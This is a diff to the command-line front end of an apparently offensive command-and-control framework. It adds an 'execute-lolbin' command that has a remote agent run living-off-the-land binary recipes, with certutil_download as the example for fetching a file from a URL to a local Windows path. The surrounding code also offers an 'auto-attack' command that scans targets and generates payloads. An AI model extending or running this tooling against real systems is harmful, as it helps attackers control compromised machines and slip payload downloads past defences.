@@ -260,8 +260,11 @@ def main():
     control_subparsers = control_parser.add_subparsers(dest="control_command", help="Control commands")
     control_subparsers.required = True
     shutdown_parser = control_subparsers.add_parser("shutdown", help="Shutdown the C2 agent.")
-    shutdown_parser.add_argument("--target", required=True, help="The base URL of the agent (e.g., https://127.0.0.1:8888).")
-    shutdown_parser.add_argument("--token", required=True, help="The C2 authentication token.")
+    lolbin_parser = control_subparsers.add_parser("execute-lolbin", help="Execute a LOLBin command on the agent.")
+    lolbin_parser.add_argument("--lolbin", required=True, help="The name of the LOLBin recipe to use (e.g., certutil_download).")
+    lolbin_parser.add_argument("--params", required=True, help='JSON string of parameters for the LOLBin (e.g., \'{\"url\":\"http://example.com/file\",\"local_path\":\"C:\\\\temp\\\\file\"}\').')
+    control_parser.add_argument("--target", required=True, help="The base URL of the agent (e.g., https://127.0.0.1:8888).")
+    control_parser.add_argument("--token", required=True, help="The C2 authentication token.")
 
     # --- Auto-Attack Command ---
     auto_attack_parser = subparsers.add_parser("auto-attack", help="Automatically scan a target, find vulnerabilities, and generate payloads.")
@@ -306,6 +309,14 @@ def main():
         if args.control_command == "shutdown":
             result = controller.shutdown()
             print(json.dumps(result, indent=4))
+        elif args.control_command == "execute-lolbin":
+            try:
+                params = json.loads(args.params)
+                result = controller.execute_lolbin(args.lolbin, params)
+                print(json.dumps(result, indent=4))
+            except json.JSONDecodeError:
+                logger.error("Invalid JSON format for --params argument.")
+                sys.exit(1)
         sys.exit(0)
 
     if args.command == "serve":
